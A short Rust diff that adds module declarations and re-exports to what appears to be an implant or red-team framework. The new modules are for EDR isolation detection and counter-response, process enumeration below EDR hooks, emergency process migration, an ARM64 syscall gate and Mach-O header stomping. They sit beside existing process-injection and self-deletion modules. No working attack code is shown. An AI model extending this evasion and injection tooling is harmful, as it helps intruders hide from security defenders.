@@ -63,6 +63,24 @@ pub mod process_injector;
 pub mod pool_party;
 pub mod header_stomper;
 
+// ── New: Threat Response Modules ─────────────────────────────────────────────
+// EDR isolation detection + counter-response
+pub mod isolation_detector;
+// Direct NTAPI PID enumeration (below EDR hooks)
+pub mod pid_hunter;
+// Emergency process migration when detection is imminent
+pub mod process_migrator;
+// Watchdog is already present
+pub mod watchdog;
+
+// ── Architecture-specific: ARM64 / AArch64 syscall gate ──────────────────────
+#[cfg(target_arch = "aarch64")]
+pub mod syscall_aarch64;
+
+// ── macOS: Mach-O header stomper (replaces PE stomper on macOS) ──────────────
+#[cfg(target_os = "macos")]
+pub mod header_stomper_macho;
+
 // 
 // RE-EXPORTS FOR CONVENIENCE
 // 
@@ -80,6 +98,18 @@ pub use self_deletion::{delete_self, DeletionMethod, DeletionResult};
 pub use process_injector::{ProcessInjector, InjectionMethod, InjectionResult};
 pub use pool_party::{PoolPartyInjector, PoolPartyVariant, PoolPartyResult};
 pub use header_stomper::{stomp_self, stomp_module, is_stomped, StompResult};
+
+// AArch64 syscall gate
+#[cfg(target_arch = "aarch64")]
+pub use syscall_aarch64::{init as init_aarch64_syscalls, syscall_by_name, Aarch64SyscallManager};
+
+// macOS Mach-O stomper (present alongside PE stomper — they're OS-gated)
+#[cfg(target_os = "macos")]
+pub use header_stomper_macho::{
+    stomp_self as stomp_self_macho,
+    stomp_module as stomp_module_macho,
+    is_stomped as is_stomped_macho,
+};
 
 // Indirect Syscalls
 pub use indirect_syscall::{IndirectSyscallManager, SyscallInfo};
